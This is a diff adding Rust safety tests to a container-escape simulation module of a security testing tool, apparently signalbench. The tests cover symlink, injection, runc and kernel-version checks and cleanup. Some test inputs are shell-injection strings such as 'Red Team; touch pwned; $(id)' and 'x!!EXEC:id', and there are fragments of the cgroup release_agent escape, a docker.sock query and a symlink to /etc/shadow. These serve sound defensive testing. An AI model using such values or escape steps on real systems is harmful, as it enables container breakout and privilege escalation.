+            assert!(!line.contains("> /proc/sys"), "{line}");
+            assert!(!line.contains("\"--make-private\""), "{line}");
+            if line.contains("--make-shared\"") || line.contains("\"--make-rslave") {
+                assert!(line.starts_with("for args in"), "through mount_in_own_namespace: {line}");
+            }
+        }
+        for setting in ["core_pattern", "modprobe", "panic"] {
+            let direct = format!("fs::write(\"/proc/sys/kernel/{setting}\"");
+            assert!(!code.contains(&direct), "{direct}");
+        }
+        let run = settings_finding(&kernel_settings());
+        assert!(run.starts_with("[SAFE] Verified"), "{run}");
+    }
+
+    /// S12: `chmod u+s <mount>/signalbench_suid_shared_test` as root, by path,
+    /// in a directory another user can write to.
+    #[test]
+    fn suid_tests_are_not_made_where_another_user_could_swap_the_file() {
+        let d = tempfile::tempdir().unwrap();
+        let mount = d.path().join("shared");
+        fs::create_dir(&mount).unwrap();
+        fs::set_permissions(&mount, fs::Permissions::from_mode(0o755)).unwrap();
+        shared_suid_target(mount.to_str().unwrap()).unwrap();
+        for open in [0o777, 0o775, 0o1777] {
+            fs::set_permissions(&mount, fs::Permissions::from_mode(open)).unwrap();
+            assert!(shared_suid_target(mount.to_str().unwrap()).is_err(), "{open:o}");
+        }
+        assert!(shared_suid_target("/nonexistent/mount").is_err());
+        // the check stands before the file and the chmods
+        let source = include_str!("container_escape.rs");
+        let run = &source[source.find("impl AttackTechnique for SuidPrivilegeEscape").unwrap()..];
+        let check = run.find("shared_suid_target(&mount.target)").unwrap();
+        assert!(check < run.find("write_private(&test_path").unwrap());
+        assert!(check < run.find(".args([\"u+s\", &test_path])").unwrap());
+    }
+
+    /// In a container release_agent named a path in the host's /tmp that any
+    /// user of the host could make before the kernel, as root, ran it.
+    #[test]
+    fn a_containers_release_agent_names_nothing_a_host_user_can_make() {
+        let payload = "/tmp/signalbench_cgroup_escape_x/cgroup_escape_payload.sh";
+        assert_eq!(release_agent_target(true, payload), payload);
+        let agent = release_agent_target(false, payload);
+        assert_eq!(Path::new(agent).parent(), Some(Path::new("/")), "{agent}");
+        assert!(!kernel_runs_ours(true, payload));
+    }
+
+    /// v1.10 rc 2, CE-6: `docker pull alpine:latest` moved the name off the
+    /// image the host had, for good.
+    #[tokio::test]
+    async fn an_image_name_the_pull_moved_is_put_back() {
+        let d = tempfile::tempdir().unwrap();
+        // tags/<name> holds the ID; images/<id> is there while the image is
+        let script = d.path().join("docker");
+        fs::write(
+            &script,
+            format!(
+                "cd '{}'; echo \"$*\" >> log\n\
+                 case \"$1\" in\n\
+                 images) cat \"tags/$4\" 2>/dev/null; exit 0;;\n\
+                 tag) [ -e \"images/$2\" ] && echo \"$2\" > \"tags/$3\";;\n\
+                 image) grep -lx \"$5\" tags/* | wc -l;;\n\
+                 rmi) rm \"images/$2\";;\n\
+                 esac\n",
+                d.path().display()
+            ),
+        )
+        .unwrap();
+        let docker = ["sh", script.to_str().unwrap()];
+        for dir in ["tags", "images"] {
+            fs::create_dir(d.path().join(dir)).unwrap();
+        }
+        let tag = |name: &str, id: &str| fs::write(d.path().join("tags").join(name), format!("{id}\n")).unwrap();
+        let image = |id: &str| d.path().join("images").join(id);
+        let named = || fs::read_to_string(d.path().join("tags/alpine:latest")).unwrap();
+        for id in ["old", "new"] {
+            fs::write(image(id), b"").unwrap();
+        }
+        tag("alpine:latest", "new"); // after the pull
+        restore_image_tag(&docker, "alpine:latest", "old").await.unwrap();
+        assert_eq!(named(), "old\n");
+        assert!(!image("new").exists() && image("old").exists());
+        // nothing moved: nothing done
+        fs::remove_file(d.path().join("log")).unwrap();
+        restore_image_tag(&docker, "alpine:latest", "old").await.unwrap();
+        assert_eq!(fs::read_to_string(d.path().join("log")).unwrap(), "images -q --no-trunc alpine:latest\n");
+        // the newer one had a name of its own before the run: it stays
+        fs::write(image("new"), b"").unwrap();
+        tag("alpine:3.22", "new");
+        tag("alpine:latest", "new");
+        restore_image_tag(&docker, "alpine:latest", "old").await.unwrap();
+        assert!(named() == "old\n" && image("new").exists());
+        // the old one is gone: said, not passed over
+        tag("alpine:latest", "new");
+        let e = restore_image_tag(&docker, "alpine:latest", "gone").await.unwrap_err();
+        assert!(e.contains("was gone before"), "{e}");
+        // and the run lists it before the pull
+        let source = include_str!("container_escape.rs");
+        let listed = source.find("docker_image_was:alpine:latest={id}").unwrap();
+        assert!(listed < source.find(".args([\"pull\", \"alpine:latest\"])").unwrap());
+    }
+
+    /// v1.10 rc 2, CE-7: in a chroot the namespaces are the host's and the
+    /// path is not: the kernel ran what stood there in the real /tmp.
+    #[test]
+    fn a_payload_is_only_ours_when_the_kernels_root_has_the_same_file() {
+        let d = tempfile::tempdir().unwrap();
+        let payload = d.path().join("payload.sh");
+        fs::write(&payload, b"ours").unwrap();
+        let path = payload.to_str().unwrap();
+        assert!(same_file_from(Path::new("/"), path));
+        // a root where somebody made the same path, and one without it
+        let root = d.path().join("root");
+        assert!(!same_file_from(&root, path));
+        let theirs = root.join(path.trim_start_matches('/'));
+        fs::create_dir_all(theirs.parent().unwrap()).unwrap();
+        fs::write(&theirs, b"theirs").unwrap();
+        assert!(!same_file_from(&root, path));
+        assert!(!kernel_runs_ours(false, "/nonexistent/payload.sh"));
+    }
+
+    /// v1.10 rc 2, CE-1: `cat`, `sh`, `id` and `rm` in another root were
+    /// looked up through a PATH nobody had checked there.
+    #[test]
+    fn commands_in_another_root_are_never_found_in_usr_local() {
+        for dir in OTHER_ROOT_PATH.split(':') {
+            assert!(["/usr/sbin", "/usr/bin", "/sbin", "/bin"].contains(&dir), "{dir}");
+        }
+        let source = include_str!("container_escape.rs");
+        let code = &source[..source.find("mod val110_tests").unwrap()];
+        let mut sites = 0;
+        for program in ["nsenter", "chroot"] {
+            assert!(enters_another_root(program));
+            for (at, call) in code.match_indices(&format!("Command::new(\"{program}\")")) {
+                let set = code[at + call.len()..].trim_start().starts_with(".env(\"PATH\", OTHER_ROOT_PATH)");
+                // into PID 1's pid namespace only: the root stays ours
+                let own_root = code[at..].starts_with(
+                    "Command::new(\"nsenter\")\n                    .args([\"--target\", \"1\", \"--pid\", \"--\", \"ps\", \"aux\"])",
+                );
+                assert!(set || own_root, "{}", &code[at..at + 160]);
+                sites += 1;
+            }
+        }
+        assert!(sites >= 9, "{sites}");
+        let docker = &code[code.find("Executing: docker run with chroot /host").unwrap()..];
+        let docker = &docker[..docker.find(".limit(DOCKER_LIMIT)").unwrap()];
+        let path = docker.find("PATH={OTHER_ROOT_PATH}").expect("docker run -e PATH");
+        assert!(path < docker.find("\"chroot\"").unwrap());
+        assert!(!enters_another_root("docker"));
+    }
+
+    /// ... and /usr/sbin and /sbin, which it holds now, are checked too.
+    #[test]
+    fn every_directory_of_the_other_roots_path_is_checked() {
+        for part in OTHER_ROOT_PATH.split(':').map(|p| p.trim_start_matches('/')) {
+            let d = tempfile::tempdir().unwrap();
+            let root = d.path().join("host");
+            for p in ["", "usr", part] {
+                fs::create_dir_all(root.join(p)).unwrap();
+                fs::set_permissions(root.join(p), fs::Permissions::from_mode(0o755)).unwrap();
+            }
+            trusted_root(root.to_str().unwrap()).unwrap();
+            fs::set_permissions(root.join(part), fs::Permissions::from_mode(0o775)).unwrap();
+            assert!(trusted_root(root.to_str().unwrap()).is_err(), "{part}");
+        }
+    }
+
+    /// ACC-1's class: T1611-CVE ran /usr/local/bin/runc by its path, past the
+    /// check of PATH.
+    #[test]
+    fn a_runc_another_user_can_change_is_never_run() {
+        let d = tempfile::tempdir().unwrap();
+        let runc = d.path().join("runc");
+        fs::write(&runc, b"").unwrap();
+        for (mode, ok) in [(0o755, true), (0o777, false)] {
+            fs::set_permissions(&runc, fs::Permissions::from_mode(mode)).unwrap();
+            assert_eq!(trusted_program(&runc).is_ok(), ok, "file {mode:o}");
+            fs::set_permissions(&runc, fs::Permissions::from_mode(0o755)).unwrap();
+            fs::set_permissions(d.path(), fs::Permissions::from_mode(mode)).unwrap();
+            assert_eq!(trusted_program(&runc).is_ok(), ok, "directory {mode:o}");
+            fs::set_permissions(d.path(), fs::Permissions::from_mode(0o755)).unwrap();
+        }
+        let source = include_str!("container_escape.rs");
+        let checked = source.find("trusted_program(Path::new(runc_path))").unwrap();
+        assert!(checked < source.find("Command::new(runc_path)").unwrap());
+    }
+
+    /// v1.10 rc 2, CE-3: runc 1.1.12 was "vulnerable" for its "spec: 1.0.2-dev".
+    #[test]
+    fn a_patched_runc_is_not_called_vulnerable() {
+        let of = |v: &str| {
+            runc_cve_2019_5736(&format!("runc version {v}\ncommit: v1.1.12-0-g51d5e946\nspec: 1.0.2-dev\ngo: go1.20.13\n"))
+        };
+        for patched in ["1.1.12", "1.0.0-rc6", "1.0.0-rc10+dev", "1.0.0-rc.93", "1.0.0", "1.0.0~rc93+ds1", "1.3.0"] {
+            assert_eq!(of(patched), Some(false), "{patched}");
+        }
+        for old in ["1.0.0-rc5", "1.0.0-rc5+dev", "1.0.0-rc2", "0.1.1", "0.1.1+dfsg1"] {
+            assert_eq!(of(old), Some(true), "{old}");
+        }
+        for none in ["", "crun version 1.8.1\n", "runc version spec: 1.0.0\n"] {
+            assert_eq!(runc_cve_2019_5736(none), None, "{none}");
+        }
+    }
+
+    /// ... and every 5.8 to 5.15 kernel had Dirty Pipe, fixed or not.
+    #[test]
+    fn a_kernel_is_judged_by_its_patch_level_and_a_distributions_is_not_judged() {
+        use KernelCve::{CannotTell, NotAffected, Vulnerable};
+        for (release, pipe, cow) in [
+            ("5.15.24", Vulnerable, NotAffected),
+            ("5.15.25", NotAffected, NotAffected),
+            ("5.15.150", NotAffected, NotAffected),
+            ("5.10.101", Vulnerable, NotAffected),
+            ("5.10.102", NotAffected, NotAffected),
+            ("5.16.10", Vulnerable, NotAffected),
+            ("5.16.11", NotAffected, NotAffected),
+            ("5.13.19", Vulnerable, NotAffected),
+            ("5.15.0-91-generic", CannotTell, NotAffected),
+            ("5.14.0-362.8.1.el9_3.x86_64", CannotTell, NotAffected),
+            ("5.10.0-28-amd64", CannotTell, NotAffected),
+            ("5.7.19", NotAffected, NotAffected),
+            ("6.8.0", NotAffected, NotAffected),
+            ("6.8.0-45-generic", NotAffected, NotAffected),
+            ("4.8.2", NotAffected, Vulnerable),
+            ("4.8.3", NotAffected, NotAffected),
+            ("4.4.0-210-generic", NotAffected, CannotTell),
+            ("3.10.0-1160.el7.x86_64", NotAffected, CannotTell),
+            ("4.19.0-26-amd64", NotAffected, NotAffected),
+        ] {
+            assert_eq!(kernel_cves(release), Some((pipe, cow)), "{release}");
+        }
+        assert_eq!(kernel_cves("unknown"), None);
+    }
+
+    /// v1.10 rc 2, CE-4: a line of /proc/self/mountinfo cut at byte 100, in
+    /// the middle of a character of a mount point any user can choose.
+    #[test]
+    fn a_mountinfo_line_is_never_cut_through_a_character() {
+        for pad in 0..2 {
+            let line = format!("99 1 0:50 / /home/bob/overlay{}{} rw - fuse x rw", "x".repeat(pad), "\u{e9}".repeat(60));
+            assert!(line.len() > 100);
+            assert!(head(&line, 100).contains("overlay"));
+        }
+        let source = include_str!("container_escape.rs");
+        let code = &source[..source.find("mod val110_tests").unwrap()];
+        let cut = regex::Regex::new(r"&\w+\[\.\.\d+\]").unwrap();
+        assert!(cut.find(code).is_none(), "{:?}", cut.find(code));
+    }
+
+    /// v1.10 rc 2, CE-8: output_dir and socket_path went into bash -c lines
+    /// unquoted.
+    #[tokio::test]
+    async fn a_parameter_is_one_word_of_a_shell_line() {
+        let d = tempfile::tempdir().unwrap();
+        let dir = d.path().join("Red Team; touch pwned; $(id)");
+        fs::create_dir(&dir).unwrap();
+        let file = dir.join("cgroup.procs");
+        let path = file.to_str().unwrap();
+        let bash = |line: String| async move {
+            let out = Command::new("bash").args(["-c", &line]).current_dir(d.path()).output().await.unwrap();
+            assert!(out.status.success(), "{line}: {out:?}");
+            assert_eq!(fs::read_dir(d.path()).unwrap().count(), 1, "{line}");
+            fs::read_to_string(path).unwrap()
+        };
+        assert_eq!(bash(echo_line("1", path)).await, "1\n");
+        // (a fresh file for the second line)
+        assert_eq!(echo_line("/tmp/x/payload.sh", "/tmp/x/release_agent"), "echo /tmp/x/payload.sh > /tmp/x/release_agent");
+        assert_eq!(
+            trigger_line("/tmp/x/cgroup.procs"),
+            "sh -c 'echo $$ > /tmp/x/cgroup.procs && exit 0' 2>/dev/null || true",
+            "the line is what it was"
+        );
+        assert_eq!(
+            socat_line("/var/run/docker.sock").unwrap(),
+            "echo -e 'GET /version HTTP/1.0\\r\\n\\r\\n' | socat - UNIX-CONNECT:/var/run/docker.sock 2>/dev/null | head -20"
+        );
+        assert!(socat_line("/run/my docker.sock").unwrap().contains("'UNIX-CONNECT:/run/my docker.sock'"));
+        for more in ["x; id; #", "x!!EXEC:id", "x,fork", "$(id)", ""] {
+            assert_eq!(socat_line(more), None, "{more}");
+        }
+    }
+
+    #[tokio::test]
+    async fn the_trigger_reaches_a_cgroup_whose_path_has_spaces() {
+        let d = tempfile::tempdir().unwrap();
+        let dir = d.path().join("Red Team; touch pwned");
+        fs::create_dir(&dir).unwrap();
+        let procs = dir.join("cgroup.procs");
+        let line = trigger_line(procs.to_str().unwrap());
+        let out = Command::new("bash").args(["-c", &line]).current_dir(d.path()).output().await.unwrap();
+        assert!(out.status.success(), "{out:?}");
+        assert!(fs::read_to_string(&procs).unwrap().trim().parse::<u32>().is_ok());
+        assert_eq!(fs::read_dir(d.path()).unwrap().count(), 1);
+    }
+
+    /// v1.10 rc 2, CE-9: the verdict counted a tag nothing pushed, and
+    /// "writable" was read off the mode of a file on a read-only mount.
+    #[test]
+    fn a_setting_that_can_be_written_is_an_escape_vector() {
+        let f = |tags: &[&str]| tags.iter().map(|t| t.to_string()).collect::<Vec<_>>();
+        let none = f(&["[INFO] core_pattern permissions: 644 (writable: false)", "[WARNING] core_pattern uses userspace handler"]);
+        assert!(breakout_verdict(&none).contains("No direct escape vectors"));
+        let two = f(&["[VULN] core_pattern is writable", "[INFO] x", "[VULN] kernel.modprobe is writable"]);
+        assert!(breakout_verdict(&two).contains("2 escape vectors detected"), "{}", breakout_verdict(&two));
+        let d = tempfile::tempdir().unwrap();
+        let file = d.path().join("setting");
+        fs::write(&file, b"core").unwrap();
+        assert!(can_write(file.to_str().unwrap()));
+        assert!(!can_write("/nonexistent/setting"));
+        if unsafe { libc::geteuid() } != 0 {
+            // mode 0644, root's: the mode bits said yes
+            assert!(!can_write("/proc/sys/kernel/core_pattern"));
+        }
+    }
+
+    /// v1.10 rc 2, CE-10: the links the run makes in its own directory were
+    /// "successful operations - potential escape vectors found".
+    #[test]
+    fn what_a_runc_escape_prepares_is_not_an_escape() {
+        let f = |tags: &[&str]| tags.iter().map(|t| t.to_string()).collect::<Vec<_>>();
+        let prepared = f(&["[EXEC] Symlink created: a -> b", "[EXEC] stat succeeded: x", "[INFO] Write to core_pattern blocked: x"]);
+        assert_eq!(
+            runc_verdict("CVE-2025-31133", true, &prepared, "Masked paths"),
+            "CVE-2025-31133: Masked paths appear protected"
+        );
+        let mut open = prepared.clone();
+        open.push("[OK] core_pattern opened for writing - escape possible!".to_string());
+        let v = runc_verdict("CVE-2025-31133", true, &open, "Masked paths");
+        assert!(v.starts_with("CVE-2025-31133: 1 protection(s) did not hold"), "{v}");
+        let host = runc_verdict("CVE-2025-31133", false, &open, "Masked paths");
+        assert!(host.starts_with("Host, not a container: escape verdict not applicable"), "{host}");
+        // [OK] in the three techniques is only what the verdict may count
+        let source = include_str!("container_escape.rs");
+        let runs = &source[source.find("impl AttackTechnique for RunCMaskedPathEscape").unwrap()
+            ..source.find("mod val110_tests").unwrap()];
+        for line in runs.lines().filter(|l| l.contains("\"[OK]")) {
+            assert!(
+                ["let shown = if onto.starts_with(\"/proc/\")", "Console bind mount", "Write to hostname"]
+                    .iter()
+                    .any(|counted| line.contains(counted)),
+                "{line}"
+            );
+        }
+    }
+
+    /// v1.10 rc 2, CE-11: `modprobe rootkit` loads the module of that name on
+    /// a machine that has one.
+    #[tokio::test]
+    async fn a_module_that_exists_is_never_loaded() {
+        let d = tempfile::tempdir().unwrap();
+        let (script, log) = (d.path().join("modprobe"), d.path().join("log"));
+        fs::write(
+            &script,
+            format!(
+                "echo \"$*\" >> '{}'\ncase \"$*\" in *rootkit) [ -e '{}' ] && exit 0;; esac\n\
+                 echo \"modprobe: FATAL: Module $1 not found\" >&2; exit 1\n",
+                log.display(),
+                d.path().join("installed").display()
+            ),
+        )
+        .unwrap();
+        let modprobe = ["sh", script.to_str().unwrap()];
+        let finding = load_missing_module(&modprobe, "rootkit").await;
+        assert_eq!(finding, "[EXEC] modprobe rootkit - FAILED (module not found - expected)");
+        assert_eq!(fs::read_to_string(&log).unwrap(), "--show-depends rootkit\nrootkit\n");
+        fs::write(d.path().join("installed"), b"").unwrap();
+        fs::write(&log, b"").unwrap();
+        let finding = load_missing_module(&modprobe, "rootkit").await;
+        assert!(finding.starts_with("[SAFE] modprobe rootkit - not run"), "{finding}");
+        assert_eq!(fs::read_to_string(&log).unwrap(), "--show-depends rootkit\n");
+        let info = KernelModuleEscape {}.info().description;
+        for name in FAKE_MODULES {
+            assert!(info.contains(name), "{name}: {info}");
+        }
+    }
+
+    /// v1.10 rc 2, CE-12: on a plain host T1611-PIDNS and -PRIV logged
+    /// "[CRITICAL] Host filesystem access VERIFIED".
+    #[test]
+    fn only_an_escape_is_critical() {
+        let seen = VerificationResult { verified: true, evidence: "PID 1 comm='systemd'".to_string() };
+        assert_eq!(verification_lines("T1611-PIDNS", &seen, None), ["[T1611-PIDNS] [VERIFIED] PID 1 comm='systemd'"]);
+        assert_eq!(
+            verification_lines("T1611-PIDNS", &seen, Some("Host PID namespace access"))[1],
+            "[T1611-PIDNS] [CRITICAL] Host PID namespace access VERIFIED: PID 1 comm='systemd'"
+        );
+        let not = VerificationResult { verified: false, evidence: "x".to_string() };
+        assert_eq!(verification_lines("T", &not, Some("y")), ["[T] [UNVERIFIED] x"]);
+        let in_container = detect_container_environment_with_prefix("test").is_container;
+        assert_eq!(if_escaped("test", "x").is_some(), in_container);
+        let source = include_str!("container_escape.rs");
+        for (technique, check) in [("T1611-PIDNS", "pidns_result"), ("T1611-PRIV", "comm_check")] {
+            let call = format!("\"{technique}\",\n");
+            let at = source
+                .match_indices("log_verification(")
+                .map(|(at, _)| &source[at..at + 260])
+                .find(|c| c.contains(&call) && c.contains(check))
+                .unwrap();
+            assert!(at.contains("if_escaped("), "{at}");
+        }
+    }
+
+    /// A v1 hierarchy the host uses had its release_agent cleared.
+    #[tokio::test]
+    async fn a_release_agent_is_put_back_and_cleanup_says_when_it_is_not() {
+        let d = tempfile::tempdir().unwrap();
+        let agent = d.path().join("release_agent");
+        let path = agent.to_str().unwrap();
+        for before in ["/lib/systemd/systemd-cgroups-agent\n", "\n", ""] {
+            fs::write(&agent, "/tmp/x/cgroup_escape_payload.sh\n").unwrap();
+            restore_release_agent(path, before).unwrap();
+            assert_eq!(fs::read_to_string(&agent).unwrap().trim_end(), before.trim_end());
+        }
+        let e = restore_release_agent("/nonexistent/release_agent", "x").unwrap_err();
+        let e = CgroupReleaseAgentEscape {}
+            .cleanup(&[format!("not_undone:{e}")])
+            .await
+            .unwrap_err();
+        assert!(e.contains("release_agent not restored to 'x'"), "{e}");
+    }
+
+    /// `touch /tmp/signalbench_mount_test` as root followed a planted link:
+    /// one to /etc/nologin locks every user out.
+    #[tokio::test]
+    async fn a_touch_test_never_follows_a_planted_link_and_leaves_nothing() {
+        let d = tempfile::tempdir().unwrap();
+        let path = d.path().join("signalbench_mount_test");
+        let (writable, finding) = touch_test(path.to_str().unwrap()).await;
+        assert!(writable && finding.contains("SUCCESS"), "{finding}");
+        assert!(fs::symlink_metadata(&path).is_err());
+        let target = d.path().join("nologin");
+        symlink(&target, &path).unwrap();
+        let (writable, finding) = touch_test(path.to_str().unwrap()).await;
+        assert!(!writable && finding.contains("not run"), "{finding}");
+        assert!(!target.exists());
+        assert!(fs::symlink_metadata(&path).unwrap().file_type().is_symlink(), "not ours to remove");
+        let (writable, _) = touch_test("/proc/signalbench_mount_test").await;
+        assert!(!writable);
+        // /var/log on Ubuntu is a group's: the file can be swapped for a link
+        // before touch opens it (rc 2, CE-5)
+        let source = include_str!("container_escape.rs");
+        let run = &source[source.find("async fn touch_test").unwrap()..];
+        let run = &run[..run.find("\nasync fn").unwrap()];
+        assert!(run.contains("made.is_ok() { &[\"-h\", \"-c\"] }") && run.contains(".args(flags)"));
+        let out = Command::new("touch").args(["-h", "-c"]).arg(&path).output().await.unwrap();
+        assert!(out.status.success() && !target.exists(), "{out:?}");
+    }
+
+    /// The run put a link to / and one to /etc/shadow in /var/log until
+    /// cleanup, for every root reader of that directory to follow.
+    #[tokio::test]
+    async fn the_log_symlink_attack_never_makes_a_link() {
+        let d = tempfile::tempdir().unwrap();
+        let link = d.path().join("signalbench_k8s_shadow");
+        let finding = attempt_symlink("/etc/shadow", link.to_str().unwrap()).await;
+        assert!(finding.starts_with("[ATTEMPT] ln -s /etc/shadow"), "{finding}");
+        // a directory put in the file's place is a taken name too (rc 2, CE-5)
+        let taken = d.path().join("taken");
+        fs::create_dir(&taken).unwrap();
+        let args = ["-s", "-T", "/etc/shadow", taken.to_str().unwrap()];
+        assert!(!Command::new("ln").args(args).output().await.unwrap().status.success());
+        fs::remove_dir(&taken).unwrap(); // (still empty)
+        assert!(include_str!("container_escape.rs").contains("Command::new(\"ln\").args([\"-s\", \"-T\", target, link])"));
+        assert_eq!(fs::read_dir(d.path()).unwrap().count(), 0);
+        symlink("/", &link).unwrap(); // someone's own: left alone
+        let finding = attempt_symlink("/etc/shadow", link.to_str().unwrap()).await;
+        assert!(finding.contains("not run"), "{finding}");
+        assert_eq!(fs::read_link(&link).unwrap(), Path::new("/"));
+    }
+
+    /// `chroot /host sh` ran /host/bin/sh as root, whoever /host belonged to.
+    #[test]
+    fn a_root_directory_another_user_can_change_is_never_run_from() {
+        let d = tempfile::tempdir().unwrap();
+        let root = d.path().join("host");
+        fs::create_dir_all(root.join("usr/bin")).unwrap();
+        for p in ["", "usr", "usr/bin"] {
+            fs::set_permissions(root.join(p), fs::Permissions::from_mode(0o755)).unwrap();
+        }
+        symlink("usr/bin", root.join("bin")).unwrap();
+        trusted_root(root.to_str().unwrap()).unwrap();
+        fs::set_permissions(root.join("usr/bin"), fs::Permissions::from_mode(0o777)).unwrap();
+        let e = trusted_root(root.to_str().unwrap()).unwrap_err();
+        assert!(e.contains("usr/bin can be changed"), "{e}");
+        fs::set_permissions(root.join("usr/bin"), fs::Permissions::from_mode(0o755)).unwrap();
+        fs::set_permissions(&root, fs::Permissions::from_mode(0o1777)).unwrap();
+        assert!(trusted_root(root.to_str().unwrap()).is_err());
+    }
+
+    /// A marker that could not be removed from the host was a debug line.
+    #[tokio::test]
+    async fn a_host_marker_left_behind_is_an_error() {
+        let d = tempfile::tempdir().unwrap();
+        let marker = d.path().join("signalbench_priv_escape_marker");
+        let path = marker.to_str().unwrap();
+        fs::write(&marker, b"x").unwrap();
+        remove_host_marker("[t]", &["env"], path).await.unwrap();
+        assert!(!marker.exists());
+        // the way in is gone, but the file can be seen from here
+        fs::write(&marker, b"x").unwrap();
+        remove_host_marker("[t]", &["false"], path).await.unwrap();
+        assert!(!marker.exists());
+        let e = remove_host_marker("[t]", &["false"], path).await.unwrap_err();
+        assert!(e.contains("not removed"), "{e}");
+    }
+
+
+    /// val110 PKC-15: cgroup v2 + private cgroupns containers read "0::/"
+    /// in /proc/1/cgroup and were taken for hosts.
+    #[test]
+    fn cgroup_v2_containers_are_recognised() {
+        assert_eq!(
+            classify_container_signals(true, b"", Some("ext4"), "0::/", None).as_deref(),
+            Some("podman")
+        );
+        assert_eq!(
+            classify_container_signals(false, b"PATH=/bin\0container=lxc\0TERM=dumb\0", None, "0::/", None)
+                .as_deref(),
+            Some("lxc")
+        );
+        assert_eq!(
+            classify_container_signals(false, b"", None, "0::/init.scope", Some("systemd-nspawn"))
+                .as_deref(),
+            Some("systemd-nspawn")
+        );
+        assert_eq!(
+            classify_container_signals(false, b"", Some("overlay"), "0::/\n", None).as_deref(),
+            Some("overlay-root")
+        );
+        // a systemd host: PID 1 in /init.scope, no markers -- even on an overlay root
+        assert_eq!(
+            classify_container_signals(false, b"HOME=/\0", Some("overlay"), "0::/init.scope", Some("none")),
+            None
+        );
+        assert_eq!(
+            classify_container_signals(false, b"", Some("ext4"), "0::/", None),
+            None
+        );
+    }
+
+    #[test]
+    fn root_fstype_is_read_from_mountinfo() {
+        let mi = "22 1 8:1 / / rw,relatime shared:1 - ext4 /dev/sda1 rw\n\
+                  30 22 0:26 / /tmp rw shared:2 - tmpfs tmpfs rw\n";
+        assert_eq!(root_fstype_from_mountinfo(mi).as_deref(), Some("ext4"));
+        let mi = "300 280 0:50 / / rw,relatime - overlay overlay rw,lowerdir=/l\n";
+        assert_eq!(root_fstype_from_mountinfo(mi).as_deref(), Some("overlay"));
+    }
+
+    /// val110 PKC-16: escape verdicts were given on bare hosts.
+    #[test]
+    fn host_verdicts_say_not_applicable() {
+        let v = "cgroup release_agent escape potentially possible".to_string();
+        assert_eq!(host_qualified_verdict(true, v.clone()), v);
+        let h = host_qualified_verdict(false, v);
+        assert!(h.starts_with("Host, not a container: escape verdict not applicable"), "{h}");
+    }
+
+    /// val110 PKC-08: the rdma v1 hierarchy outlived the run.
+    #[test]
+    fn proc_cgroups_hierarchy_is_parsed() {
+        let c = "#subsys_name\thierarchy\tnum_cgroups\tenabled\n\
+                 cpu\t0\t47\t1\nrdma\t1\t2\t1\nmisc\t0\t47\t1\n";
+        assert_eq!(cgroup_v1_hierarchy(c, "rdma"), Some(1));
+        assert_eq!(cgroup_v1_hierarchy(c, "cpu"), Some(0));
+        assert_eq!(cgroup_v1_hierarchy(c, "memory"), None);
+        assert_eq!(cgroup_v1_num_cgroups(c, "rdma"), Some(2));
+        assert_eq!(cgroup_v1_num_cgroups(c, "cpu"), Some(47));
+    }
+
+    /// val110 PKC-14: on a host the RunC escapes said success while skipping.
+    #[tokio::test]
+    async fn runc_escapes_on_a_host_are_unavailable_not_executed() {
+        if detect_container_environment_with_prefix("test").is_container {
+            eprintln!("running inside a container: the host case cannot be tested here");
+            return;
+        }
+        let config = TechniqueConfig::default();
+        let techniques: Vec<Box<dyn AttackTechnique>> = vec![
+            Box::new(RunCMaskedPathEscape {}),
+            Box::new(RunCConsoleEscape {}),
+            Box::new(RunCProcfsEscape {}),
+        ];
+        for t in techniques {
+            let r = t.execute(&config, false).await.unwrap();
+            assert_eq!(
+                result_state(&r, false),
+                State::Unavailable,
+                "{}: {}",
+                r.technique_id,
+                r.message
+            );
+        }
+    }
+
+    /// v1.10 rc 2, F8 and TG-7: every mount of T1611.012 to .014 that a root
+    /// run makes is in a namespace whose mounts the host does not see.
+    #[test]
+    fn mounts_are_made_in_a_private_namespace() {
+        assert_eq!(OWN_MOUNTS, ["--mount", "--propagation", "private"]);
+        let source = include_str!("container_escape.rs");
+        let made = source.split("async fn mount_in_own_namespace").nth(1).unwrap();
+        let made = made.split("\n}\n").next().unwrap();
+        assert!(made.contains("Command::new(\"unshare\").args(OWN_MOUNTS).arg(\"mount\")"), "{made}");
+    }
+
 }
